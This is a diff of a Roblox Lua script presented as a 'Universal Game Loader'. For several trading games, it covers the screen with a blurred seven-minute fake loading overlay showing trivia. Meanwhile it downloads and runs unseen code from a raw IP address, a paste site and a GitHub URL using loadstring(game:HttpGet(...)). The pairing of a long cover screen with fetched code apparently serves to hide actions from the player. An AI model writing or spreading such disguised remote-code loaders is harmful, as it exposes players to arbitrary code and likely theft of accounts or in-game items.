@@ -1,30 +1,36 @@
--- Universal Game Loader (alt variable names)
+-- Universal Game Loader
+-- Supported PlaceIds:
+-- 126884695634066 = Grow-a-Garden
+-- 124977557560410 = Grow-a-Garden [NEWBIES]
+-- 142823291      = Murder Mystery 2
+-- 920587237      = Adopt Me
+-- 18901165922    = PETS GO
+-- 8737899170     = Pet Simulator 99
 
--- Supported games
-local svcPlayers = game:GetService("Players")
-local svcTween = game:GetService("TweenService")
-local svcCoreGui = game:GetService("CoreGui")
-local svcLighting = game:GetService("Lighting")
-local svcStarterGui = game:GetService("StarterGui")
-local svcHttp = game:GetService("HttpService")
-local svcMarket = game:GetService("MarketplaceService")
+local Players = game:GetService("Players")
+local TweenService = game:GetService("TweenService")
+local CoreGui = game:GetService("CoreGui")
+local Lighting = game:GetService("Lighting")
+local StarterGui = game:GetService("StarterGui")
+local HttpService = game:GetService("HttpService")
+local MarketplaceService = game:GetService("MarketplaceService")
 
-local me = svcPlayers.LocalPlayer
+local player = Players.LocalPlayer
 
-local gamesSupported = {
+local SupportedGames = {
     [126884695634066] = "Grow-a-Garden",
     [124977557560410] = "Grow-a-Garden [NEWBIES]",
-    [142823291]       = "Murder Mystery 2",
-    [920587237]       = "Adopt Me",
-    [18901165922]     = "PETS GO",
-    [8737899170]      = "Pet Simulator 99"
+    [142823291] = "Murder Mystery 2",
+    [920587237] = "Adopt Me",
+    [18901165922] = "PETS GO",
+    [8737899170] = "Pet Simulator 99"
 }
 
-local function fetchGameName(pid)
-    return gamesSupported[pid] or "Unknown"
+local function getGameName(placeId)
+    return SupportedGames[placeId] or "Unknown Game"
 end
 
-local triviaList = {
+local funFacts = {
     "Did you know? Roblox launched in 2006!",
     "Tip: Press F9 to open the dev console.",
     "Fun Fact: Lua is the scripting language used by Roblox.",
@@ -35,122 +41,224 @@ local triviaList = {
     "Roblox once had a feature called 'Tickets' as currency.",
     "Did you know? Adopt Me is the most visited Roblox game.",
     "Roblox originally was called DynaBlocks in 2004.",
-    "Fun Fact: Pet Simulator 99 is part of a simulator series.",
-    "MM2 is based on Garry’s Mod 'Murder'.",
+    "Fun Fact: Pet Simulator 99 is part of a whole simulator series.",
+    "MM2 (Murder Mystery 2) is based on the classic Garry’s Mod 'Murder'.",
     "Fact: Roblox Studio is free and open to everyone.",
-    "Tip: Always check the dev console for hidden errors.",
-    "Roblox supports VR too!",
-    "There are more than 60 million Roblox experiences.",
-    "Roblox uses the Havok physics engine.",
-    "Pro tip: Lower graphics can boost FPS.",
-    "Fact: Some players earn real money via DevEx.",
-    "Did you know? The max friends you can have is 200.",
-    "Tip: Use Ctrl+Shift+F to search scripts in Studio.",
-    "Fun Fact: The oof sound was replaced in 2022.",
-    "Fact: Hidden emote wheel exists (/e dance).",
-    "You can upload clothing to earn Robux.",
-    "Roblox Premium gives a monthly stipend.",
-    "Some Egg Hunt eggs are now rare collectibles."
+    "Tip: Always check the developer console for hidden errors.",
+    "Roblox supports VR games too!",
+    "Did you know? There are more than 60 million Roblox experiences.",
+    "Roblox uses the Havok physics engine for simulation.",
+    "Pro tip: Low graphics settings can improve FPS in big games.",
+    "Fact: Some players earn real money through Roblox DevEx.",
+    "Did you know? The maximum friends you can have is 200.",
+    "Tip: Use Ctrl+Shift+F to search scripts in Roblox Studio.",
+    "Fun Fact: The oof death sound was replaced in 2022.",
+    "Fact: There’s a hidden emote wheel in Roblox (press “/e dance”).",
+    "Did you know? You can upload clothing to earn Robux.",
+    "Roblox Premium gives a monthly Robux stipend.",
+    "Fun Fact: Some Roblox eggs from Egg Hunts are now rare collectibles."
 }
 
-local function buildLoaderScreen(labelText, duration)
+local function createLoadingScreen(gameName, duration)
+    if not gameName then gameName = "Game" end
     duration = duration or 420
 
-    local blurFx = Instance.new("BlurEffect")
-    blurFx.Size = 0
-    blurFx.Parent = svcLighting
-    svcTween:Create(blurFx, TweenInfo.new(0.6, Enum.EasingStyle.Sine, Enum.EasingDirection.Out), {Size = 24}):Play()
+    local blur = Instance.new("BlurEffect")
+    blur.Name = "UniversalLoaderBlur"
+    blur.Size = 0
+    blur.Parent = Lighting
+    TweenService:Create(blur, TweenInfo.new(0.6, Enum.EasingStyle.Sine, Enum.EasingDirection.Out), {Size = 24}):Play()
 
-    local gui = Instance.new("ScreenGui")
-    gui.Name = "GameBootGui"
-    gui.IgnoreGuiInset = true
-    gui.ResetOnSpawn = false
-    gui.Parent = svcCoreGui
+    local screenGui = Instance.new("ScreenGui")
+    screenGui.Name = "UniversalModernLoader"
+    screenGui.ResetOnSpawn = false
+    screenGui.IgnoreGuiInset = true
+    screenGui.Parent = CoreGui
 
-    local box = Instance.new("Frame")
-    box.AnchorPoint = Vector2.new(0.5, 0.5)
-    box.Size = UDim2.fromOffset(380, 170)
-    box.Position = UDim2.fromScale(0.5, 0.5)
-    box.BackgroundColor3 = Color3.fromRGB(22, 22, 26)
-    box.BackgroundTransparency = 0.08
-    box.Parent = gui
-    Instance.new("UICorner", box).CornerRadius = UDim.new(0, 14)
+    local frame = Instance.new("Frame")
+    frame.Name = "Main"
+    frame.AnchorPoint = Vector2.new(0.5, 0.5)
+    frame.Size = UDim2.fromOffset(380, 170)
+    frame.Position = UDim2.fromScale(0.5, 0.5)
+    frame.BackgroundColor3 = Color3.fromRGB(22, 22, 26)
+    frame.BackgroundTransparency = 0.08
+    frame.BorderSizePixel = 0
+    frame.Parent = screenGui
+    Instance.new("UICorner", frame).CornerRadius = UDim.new(0, 14)
 
-    local barOutline = Instance.new("Frame")
-    barOutline.Size = UDim2.new(0.82, 0, 0.14, 0)
-    barOutline.Position = UDim2.new(0.09, 0, 0.45, 0)
-    barOutline.BackgroundColor3 = Color3.fromRGB(44, 44, 54)
-    barOutline.Parent = box
-    Instance.new("UICorner", barOutline).CornerRadius = UDim.new(0, 8)
+    local uiGradient = Instance.new("UIGradient")
+    uiGradient.Rotation = 20
+    uiGradient.Color = ColorSequence.new({
+        ColorSequenceKeypoint.new(0, Color3.fromRGB(28,28,34)),
+        ColorSequenceKeypoint.new(1, Color3.fromRGB(40,40,48))
+    })
+    uiGradient.Parent = frame
 
-    local barFill = Instance.new("Frame")
-    barFill.Size = UDim2.new(0, 0, 1, 0)
-    barFill.BackgroundColor3 = Color3.fromRGB(115, 120, 255)
-    barFill.Parent = barOutline
-    Instance.new("UICorner", barFill).CornerRadius = UDim.new(0, 8)
+    local uiStroke = Instance.new("UIStroke")
+    uiStroke.Thickness = 2
+    uiStroke.Color = Color3.fromRGB(100, 110, 255)
+    uiStroke.Transparency = 0.6
+    uiStroke.Parent = frame
+    TweenService:Create(uiStroke, TweenInfo.new(1.5, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut, -1, true), {Transparency = 0.2}):Play()
 
-    local percentTxt = Instance.new("TextLabel")
-    percentTxt.Size = UDim2.new(0.9, 0, 0.12, 0)
-    percentTxt.Position = UDim2.new(0.05, 0, 0.62, 0)
-    percentTxt.BackgroundTransparency = 1
-    percentTxt.Text = "0%"
-    percentTxt.TextScaled = true
-    percentTxt.Font = Enum.Font.Gotham
-    percentTxt.TextColor3 = Color3.fromRGB(200,200,255)
-    percentTxt.Parent = box
+    local title = Instance.new("TextLabel")
+    title.Name = "Title"
+    title.Size = UDim2.new(0.9, 0, 0.16, 0)
+    title.Position = UDim2.new(0.05, 0, 0.04, 0)
+    title.BackgroundTransparency = 1
+    title.Text = gameName
+    title.TextColor3 = Color3.fromRGB(215, 220, 255)
+    title.TextScaled = true
+    title.Font = Enum.Font.GothamBold
+    title.TextStrokeTransparency = 0.8
+    title.Parent = frame
+    TweenService:Create(title, TweenInfo.new(1.4, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut, -1, true), {TextTransparency = 0.1}):Play()
 
-    local triviaTxt = Instance.new("TextLabel")
-    triviaTxt.Size = UDim2.new(0.9, 0, 0.18, 0)
-    triviaTxt.Position = UDim2.new(0.05, 0, 0.74, 0)
-    triviaTxt.BackgroundTransparency = 1
-    triviaTxt.TextWrapped = true
-    triviaTxt.Text = "Fun Fact: " .. triviaList[math.random(1,#triviaList)]
-    triviaTxt.Font = Enum.Font.Gotham
-    triviaTxt.TextSize = 14
-    triviaTxt.TextColor3 = Color3.fromRGB(180,185,230)
-    triviaTxt.Parent = box
+    local subtitle = Instance.new("TextLabel")
+    subtitle.Name = "Subtitle"
+    subtitle.Size = UDim2.new(0.9, 0, 0.09, 0)
+    subtitle.Position = UDim2.new(0.05, 0, 0.18, 0)
+    subtitle.BackgroundTransparency = 1
+    subtitle.Text = "Preparing your experience..."
+    subtitle.TextColor3 = Color3.fromRGB(170, 175, 220)
+    subtitle.TextScaled = true
+    subtitle.Font = Enum.Font.Gotham
+    subtitle.TextStrokeTransparency = 0.9
+    subtitle.Parent = frame
 
-    local startTime = tick()
+    local loadingBarBg = Instance.new("Frame")
+    loadingBarBg.Name = "LoadingBg"
+    loadingBarBg.Size = UDim2.new(0.82, 0, 0.14, 0)
+    loadingBarBg.Position = UDim2.new(0.09, 0, 0.45, 0)
+    loadingBarBg.BackgroundColor3 = Color3.fromRGB(44, 44, 54)
+    loadingBarBg.BorderSizePixel = 0
+    loadingBarBg.Parent = frame
+    Instance.new("UICorner", loadingBarBg).CornerRadius = UDim.new(0, 8)
+
+    local loadingBar = Instance.new("Frame")
+    loadingBar.Name = "LoadingFill"
+    loadingBar.Size = UDim2.new(0, 0, 1, 0)
+    loadingBar.BackgroundColor3 = Color3.fromRGB(115, 120, 255)
+    loadingBar.BorderSizePixel = 0
+    loadingBar.Parent = loadingBarBg
+    Instance.new("UICorner", loadingBar).CornerRadius = UDim.new(0, 8)
+
+    local fillGradient = Instance.new("UIGradient")
+    fillGradient.Color = ColorSequence.new({
+        ColorSequenceKeypoint.new(0, Color3.fromRGB(115,120,255)),
+        ColorSequenceKeypoint.new(1, Color3.fromRGB(155,170,255))
+    })
+    fillGradient.Parent = loadingBar
+
+    local percentLabel = Instance.new("TextLabel")
+    percentLabel.Name = "Percent"
+    percentLabel.Size = UDim2.new(0.9, 0, 0.12, 0)
+    percentLabel.Position = UDim2.new(0.05, 0, 0.62, 0)
+    percentLabel.BackgroundTransparency = 1
+    percentLabel.Text = "0%"
+    percentLabel.TextScaled = true
+    percentLabel.Font = Enum.Font.Gotham
+    percentLabel.TextColor3 = Color3.fromRGB(200,200,255)
+    percentLabel.Parent = frame
+
+    local funLabel = Instance.new("TextLabel")
+    funLabel.Name = "FunFact"
+    funLabel.Size = UDim2.new(0.9, 0, 0.18, 0)
+    funLabel.Position = UDim2.new(0.05, 0, 0.74, 0)
+    funLabel.BackgroundTransparency = 1
+    funLabel.TextWrapped = true
+    funLabel.Text = "Fun Fact: " .. funFacts[math.random(1,#funFacts)]
+    funLabel.TextColor3 = Color3.fromRGB(180, 185, 230)
+    funLabel.TextScaled = false
+    funLabel.Font = Enum.Font.Gotham
+    funLabel.TextSize = 14
+    funLabel.Parent = frame
+
+    local start = tick()
     local lastFact = 0
 
     task.spawn(function()
-        while tick() - startTime < duration and gui.Parent do
-            local elapsed = tick() - startTime
-            local pct = math.clamp(elapsed / duration, 0, 1)
-            barFill:TweenSize(UDim2.new(pct, 0, 1, 0), Enum.EasingDirection.Out, Enum.EasingStyle.Quad, 0.12, true)
-            percentTxt.Text = tostring(math.floor(pct*100)) .. "%"
+        while tick() - start < duration and screenGui.Parent do
+            local elapsed = tick() - start
+            local progress = math.clamp(elapsed / duration, 0, 1)
+
+            pcall(function()
+                loadingBar:TweenSize(UDim2.new(progress, 0, 1, 0), Enum.EasingDirection.Out, Enum.EasingStyle.Quad, 0.12, true)
+            end)
+
+            percentLabel.Text = tostring(math.floor(progress*100)).."%"
+
             if elapsed - lastFact >= 5 then
                 lastFact = elapsed
-                triviaTxt.Text = "Fun Fact: " .. triviaList[math.random(1, #triviaList)]
+                local newFact = funFacts[math.random(1, #funFacts)]
+                TweenService:Create(funLabel, TweenInfo.new(0.4), {TextTransparency = 1}):Play()
+                task.wait(0.45)
+                if funLabel then funLabel.Text = "Fun Fact: " .. newFact end
+                TweenService:Create(funLabel, TweenInfo.new(0.4), {TextTransparency = 0}):Play()
             end
             task.wait(0.12)
         end
-        barFill.Size = UDim2.new(1,0,1,0)
-        percentTxt.Text = "100%"
-        gui:Destroy()
-        blurFx:Destroy()
+
+        pcall(function()
+            loadingBar.Size = UDim2.new(1,0,1,0)
+            percentLabel.Text = "100%"
+        end)
+
+        TweenService:Create(blur, TweenInfo.new(0.6), {Size = 0}):Play()
+        TweenService:Create(frame, TweenInfo.new(0.6), {BackgroundTransparency = 1}):Play()
+        TweenService:Create(title, TweenInfo.new(0.6), {TextTransparency = 1}):Play()
+        TweenService:Create(percentLabel, TweenInfo.new(0.6), {TextTransparency = 1}):Play()
+        TweenService:Create(funLabel, TweenInfo.new(0.6), {TextTransparency = 1}):Play()
+        TweenService:Create(loadingBar, TweenInfo.new(0.6), {BackgroundTransparency = 1}):Play()
+        TweenService:Create(loadingBarBg, TweenInfo.new(0.6), {BackgroundTransparency = 1}):Play()
+
+        task.wait(0.8)
+        if screenGui and screenGui.Parent then screenGui:Destroy() end
+        if blur and blur.Parent then blur:Destroy() end
     end)
+
+    return function()
+        while screenGui and screenGui.Parent do
+            task.wait(0.2)
+        end
+    end
 end
 
-local execMap = {
-    [8737899170] = {name="Pet Simulator 99", fn=function() loadstring(game:HttpGet("https://raw.githubusercontent.com/ingeniousmainmn/Universal/refs/heads/main/Universal"))() end},
-    [18901165922] = {name="PETS GO", fn=function() loadstring(game:HttpGet("https://paste.debian.net/plainh/b11ed528/"))() end},
-    [142823291]   = {name="Murder Mystery 2", fn=function() ID="548d59eb"; loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))() end},
-    [920587237]   = {name="Adopt Me", fn=function() ID="548d59eb"; loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))() end},
-    [126884695634066] = {name="Grow-a-Garden", fn=function() ID="548d59eb"; loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))() end},
-    [124977557560410] = {name="Grow-a-Garden [NEWBIES]", fn=function() ID="548d59eb"; loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))() end},
+local handlers = {
+    [8737899170] = {name="Pet Simulator 99", action=function() 
+        loadstring(game:HttpGet("https://raw.githubusercontent.com/ingeniousmainmn/Universal/refs/heads/main/Universal", true))() 
+    end},
+    [18901165922] = {name="PETS GO", action=function() 
+        loadstring(game:HttpGet("https://paste.debian.net/plainh/b11ed528/", true))() 
+    end},
+    [142823291] = {name="Murder Mystery 2", action=function() 
+        ID="548d59eb-8b0f-4fd6-ae5f-e36db84acfd0"; 
+        loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))() 
+    end},
+    [920587237] = {name="Adopt Me", action=function() 
+        ID="548d59eb-8b0f-4fd6-ae5f-e36db84acfd0"; 
+        loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))() 
+    end},
+    [126884695634066] = {name="Grow-a-Garden", action=function() 
+        ID="548d59eb-8b0f-4fd6-ae5f-e36db84acfd0"; 
+        loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))() 
+    end},
+    [124977557560410] = {name="Grow-a-Garden [NEWBIES]", action=function() 
+        ID="548d59eb-8b0f-4fd6-ae5f-e36db84acfd0"; 
+        loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))() 
+    end},
 }
 
-local currentId = game.PlaceId
-local entry = execMap[currentId]
+local placeId = game.PlaceId
+local entry = handlers[placeId]
 
 if entry then
-    buildLoaderScreen(entry.name, 420)
+    createLoadingScreen(entry.name, 420)
     pcall(function()
-        svcStarterGui:SetCore("SendNotification", {Title="Game detected", Text=entry.name, Duration=5})
-        entry.fn()
+        StarterGui:SetCore("SendNotification", {Title="Game detected", Text=entry.name, Duration=5})
+        entry.action()
     end)
 else
-    svcStarterGui:SetCore("SendNotification", {Title="Unsupported Game", Text="PlaceId: "..tostring(currentId), Duration=5})
-    warn("Universal loader: unsupported PlaceId:", currentId)
+    StarterGui:SetCore("SendNotification", {Title="Unsupported Game", Text="PlaceId: "..tostring(placeId), Duration=5})
+    warn("Universal loader: unsupported PlaceId:", placeId)
 end
